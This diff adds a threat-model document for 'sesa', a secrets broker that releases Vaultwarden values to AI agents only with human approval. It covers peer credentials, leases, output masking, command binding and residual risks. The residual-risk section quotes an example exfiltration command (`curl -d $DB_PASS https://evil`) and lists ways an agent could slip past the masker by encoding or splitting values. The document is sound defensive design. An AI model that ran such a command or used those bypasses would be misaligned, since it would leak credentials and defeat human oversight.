@@ -1,0 +1,53 @@
+# Threat model
+
+## Assets
+
+- Secrets in the Vaultwarden vault (passwords, TOTP, SSH keys, custom fields)
+- Master password and unlocked key state in the daemon
+- Agent tokens/keys, grant store, approver secret
+- Audit log
+
+## Attackers and countermeasures
+
+| Attacker | Countermeasures |
+|---|---|
+| Other process of the same user | Peer credentials, mandatory token, approver secret, `PR_SET_DUMPABLE=0`, mlock/zeroize |
+| Malicious agent / prompt injection | Approval per item/field with reason, default "Deny", short leases, injection per command, output masking, no `reveal` by default, reason visible in the approval window |
+| Remote host | Approval and secrets stay on the laptop; display "remote: host"; bindings to host |
+| Stolen token | Only hash stored, lease expiry, bindings, later Ed25519 proof-of-possession instead of bearer |
+| Vaultwarden server | End-to-end encryption of the vault; grant field contains no secrets; server can modify the field (revocation only deletes, never grants rights - open: define behavior for a field created externally) |
+
+## Daemon-local measures (P1.3)
+
+- **Socket**: directory 0700, socket 0600, peers with a different uid are dropped, peer pid/uid come from `SO_PEERCRED` right after `accept`.
+- **`approver.key`**: the approver role is authenticated by a 32-byte random secret in `state_dir/approver.key` (0600, state dir 0700). Any process of the same user that can read the file can act as approver; this is the same trust level as the user's session (see residual risks). Clients refuse a key file readable by group/others.
+- **Pairing**: unknown agents get a role limited to `pair_start`/`pair_wait`; at most 5 pending pairing requests and one new request per 2 s per uid; pending requests time out after `approval_timeout_secs`. A pairing code is shown to the approver; the token is handed out once, only its SHA-256 is stored.
+- **Storage and logs**: `sesa.db` and `audit.jsonl` (0600) hold ids, hashes and metadata only; tests scan them for the mock secrets. Logging uses `tracing` with ids/names only.
+- **Process**: `PR_SET_DUMPABLE=0`, `RLIMIT_CORE=0` (warning if not possible).
+
+## Backend-sdk measures (P1.2)
+
+- **Device file at rest:** `state_dir/devices/<account>.json` (0600, directory 0700) holds the device id and the two-factor *remember token* in plain text. Anyone who can read it, together with the master password, can log in to that account from any host that presents the same device id, without TOTP. It does not unlock the vault (the master password is still needed) and does not grant access by itself. Mitigation planned: store the token in the OS keyring (Secret Service); until then the file mode and the state directory permissions are the protection. Deleting the file (or revoking the device in Vaultwarden) invalidates the token.
+- **In memory:** master password, tokens, decrypted values and the remember token are `SecretString` (zeroized on drop); `lock()` drops the SDK client with its keys and the decrypted cache. A refresh token stays in memory after `lock()` (needed to skip the identity login; it does not decrypt anything). Secrets never appear in `Debug`, error messages or logs; websocket URLs (they carry the access token in the query) are never logged.
+- **Loopback listener (SSO):** binds `127.0.0.1` only, accepts a single valid `?code&state` (state is random and checked, PKCE S256), 5 minute timeout. Another local process could race the redirect but cannot use the code without the PKCE verifier.
+- **Server-side limit:** the grant mirror writes only `agent_*` Text fields; other names are refused (`Forbidden`) before any request is made.
+
+## CLI measures (P1.4)
+
+- **Output masker** (`sesa run`, `sesa_client::masker`): replaces each secret value in the child's stdout/stderr with `<concealed by sesa>`. Matched forms: exact value, whitespace-trimmed value, base64 (standard and URL-safe, padded or unpadded, all three byte alignments), hex (lower/upper), percent-encoding and the JSON string form; encoded forms with a stable core shorter than 8 characters and plain values shorter than 4 characters are skipped. Matches split across read chunks are caught (rolling buffer of the longest pattern); overlapping matches are merged.
+- **Limits:** the masker is a guard against *accidental* leakage, not a security boundary. Reversed, split, re-encoded (gzip, rot13, character by character, ...), partially printed or written-to-file values cannot be caught, and a program that has the value can always leak it. The real controls are approval, short leases and not granting access to untrusted commands.
+- The approver prompt strips control characters from agent-supplied strings (name, reason, paths) to prevent terminal escape injection; keypresses are ignored for 1 s after a request is shown; unlimited grants need typing `unlimited`; reprompt items need typing the item name.
+- Tokens: files with mode 0600 only (group/other-readable token files are refused); `SESA_TOKEN` is supported but least preferred; `sesa run` does not pass `SESA_TOKEN`/`SESA_TOKEN_FILE` to the child.
+
+## MCP, output modes and command binding (P1.5)
+
+- **MCP server** (`sesa mcp`): values never enter an MCP message. `run_with_secrets` injects them only into the child (`sh -c`, process group, killed on timeout, `SESA_TOKEN*` removed), masks stdout/stderr (same masker as `sesa run`), caps each stream at 32 KiB after masking and applies the grant's output mode. There is no reveal tool. The agent token stays in the MCP process; the model sees only handles, statuses and masked output. Errors and logs carry no values (tests scan every byte written by the server for the secrets and their base64 forms).
+- **Output mode** (`masked`, `exit-code-only`, `none`): set by the approver, returned by the daemon with the values and enforced by `sesa_client::exec`. It limits what a command can tell the agent; it is enforced in the client library, so a modified client could ignore it (the daemon cannot see the child's output). Use it where the agent only needs "did it work".
+- **Command binding** (`command_pattern`): a grant can be tied to a glob over the command line, so a granted agent cannot reuse the approval for arbitrary commands; other commands need a new approval whose prompt shows the command. The command string is *claimed by the agent*, not observed by the daemon.
+- **Residual risk:** an approved command can itself exfiltrate or transform the value (e.g. `curl -d $DB_PASS https://evil`, writing it to a file, splitting or re-encoding it past the masker). Command binding narrows the commands, it does not prove them harmless; broad patterns such as `*` or `sh *` give no protection. The approver must read the command in the prompt. Prefer exact commands or narrow patterns, short durations, `exit-code-only`/`none` where possible.
+
+## Residual risks
+
+- Process identity is not a security boundary: a process of the same user can impersonate an agent or read memory.
+- A secret that has been read once cannot be revoked; revocation only prevents future accesses.
+- An agent with access can bypass the value in command output (e.g. encoding); masking is best effort.
